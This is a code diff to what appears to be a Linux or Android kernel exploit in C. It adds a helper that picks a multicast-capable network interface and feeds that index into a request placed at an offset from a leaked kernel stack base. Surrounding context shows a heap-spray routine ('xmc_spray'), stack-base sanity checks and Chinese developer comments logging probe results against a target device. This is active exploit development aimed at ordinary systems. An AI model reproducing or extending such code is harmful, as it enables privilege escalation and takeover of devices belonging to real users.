@@ -64,6 +64,7 @@
 #include <fcntl.h>
 #include <linux/futex.h>
 #include <linux/perf_event.h>
+#include <net/if.h>
 #include <netinet/in.h>
 #include <pthread.h>
 #include <sched.h>
@@ -1607,6 +1608,34 @@ static void xmc_spray(uint64_t X, uint64_t lk)   /* ★A432: 用 MCAST 264B 先�
     (void)X;
 }
 
+static unsigned pick_ifindex(void)   /* ★A466: 必须挑 IFF_UP|IFF_MULTICAST 且非 lo 的接口（探针：wlan0 idx=9 成功，非多播接口 -99） */
+{
+    FILE *f = fopen("/proc/net/dev", "r");
+    char line[256]; unsigned idx = 0, fb = 0;
+    int sk = socket(AF_INET, SOCK_DGRAM, 0);
+    if (!f || sk < 0) { if (f) fclose(f); if (sk >= 0) close(sk); return 0; }
+    while (fgets(line, sizeof line, f)) {
+        char *c = strchr(line, ':'), *n;
+        struct ifreq ifr;
+        if (!c) continue;
+        *c = 0; n = line;
+        while (*n == ' ' || *n == '\t') n++;
+        if (!strncmp(n, "lo", 2)) continue;
+        memset(&ifr, 0, sizeof ifr);
+        strncpy(ifr.ifr_name, n, IFNAMSIZ - 1);
+        if (ioctl(sk, SIOCGIFFLAGS, &ifr) != 0) continue;
+        fb = (unsigned)ifr.ifr_flags;
+        if (!(fb & IFF_UP) || !(fb & IFF_MULTICAST)) continue;
+        if (ioctl(sk, SIOCGIFINDEX, &ifr) == 0 && ifr.ifr_ifindex > 0) {
+            idx = (unsigned)ifr.ifr_ifindex;
+            printf("[if] picked %s idx=%u flags=%#x\n", n, idx, fb);
+            break;
+        }
+    }
+    close(sk); fclose(f);
+    return idx;
+}
+
 static void stamp_waiter(void)
 {
     if ((g_stack_base & 0x3fffUL) || !g_stack_base) {   /* ★A447: 栈基不可信 ⇒ 拒绝喷涂（避免错位崩设备） */
@@ -2420,12 +2449,13 @@ static void stamp_waiter(void)
         { unsigned _ifi = 0;
           const char *_ifn = getenv("G12_MC_IF");
           if (_ifn && _ifn[0]) _ifi = if_nametoindex(_ifn);
-          if (!_ifi) _ifi = if_nametoindex("wlan0");
-          if (!_ifi) _ifi = if_nametoindex("eth0");
-          if (!_ifi) _ifi = 1;
+          if (!_ifi) _ifi = pick_ifindex();
+          if (!_ifi) _ifi = 0;   /* ★A465: 0 ⇒ 让内核按组地址自选设备（不要再用 lo=1） */
           *(uint32_t *)(buf + 0x00) = _ifi;
           { char _b[96]; snprintf(_b, sizeof _b, "ifidx=%u wlan0=%u eth0=%u", _ifi,
-              (unsigned)if_nametoindex("wlan0"), (unsigned)if_nametoindex("eth0")); mark(_b); }
+              (unsigned)if_nametoindex("wlan0"), (unsigned)if_nametoindex("eth0")); mark(_b);
+            { char _c[96]; snprintf(_c, sizeof _c, "ifpick=%u gi=%u mr_idx=%u",
+                pick_ifindex(), _ifi, (unsigned)(int)*(uint32_t *)(buf + 0x00)); mark(_c); } }
         }
         uint64_t _bufa = g_stack_base + 0x3c60UL;
         uint64_t _Xa   = _bufa + 0x30UL;
